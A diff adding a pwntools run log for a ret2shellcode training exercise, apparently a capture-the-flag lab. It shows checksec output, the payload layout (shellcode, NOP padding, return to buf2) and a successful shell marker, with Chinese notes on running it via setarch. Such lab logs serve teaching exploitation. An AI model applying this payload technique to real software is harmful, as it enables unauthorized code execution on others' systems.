@@ -1,0 +1,35 @@
+[*] '/pwn/binaries/ret2shellcode'
+    Arch:       i386-32-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled on new kernels
+    PIE:        No PIE (0x8048000)
+    Stack:      Executable
+    RWX:        Has RWX segments
+    Stripped:   No
+    Debuginfo:  Yes
+[*] buf2 = 0x804a080
+[+] buf2 地址与题目一致
+[*] shellcraft.sh() 长度 = 44 字节
+[+] shellcode 长度小于返回地址偏移
+[+] shellcode 中不含换行符（gets 会截断）
+[*] payload = shellcode + NOP 填充 + p32(buf2)，共 116 字节
+[x] Starting local process '/usr/bin/setarch'
+[+] Starting local process '/usr/bin/setarch': pid 2394
+[x] Receiving all data
+[x] Receiving all data: 1B
+[x] Receiving all data: 16B
+[x] Receiving all data: 64B
+[x] Receiving all data: 71B
+[+] Receiving all data: Done (71B)
+[*] Process '/usr/bin/setarch' stopped with exit code 0 (pid 2394)
+
+bye bye ~PWNED
+uid=1234(user) gid=1234(user) groups=1234(user)
+x86_64
+[+] 验证标记 PWNED 已出现，exploit 成功
+
+# 说明：本条在原生 x86_64 Linux（云主机，glibc 2.35）上以
+# `setarch -X` 打开 READ_IMPLIES_EXEC 运行；Apple Silicon 的 Docker Desktop
+# 通过 qemu 用户态模拟 32 位程序，qemu 不实现该 personality，故容器内无法
+# 把 .bss 映射为可执行。其余 6 个案例均在 Docker（Ubuntu 20.04, glibc 2.31）内完成。
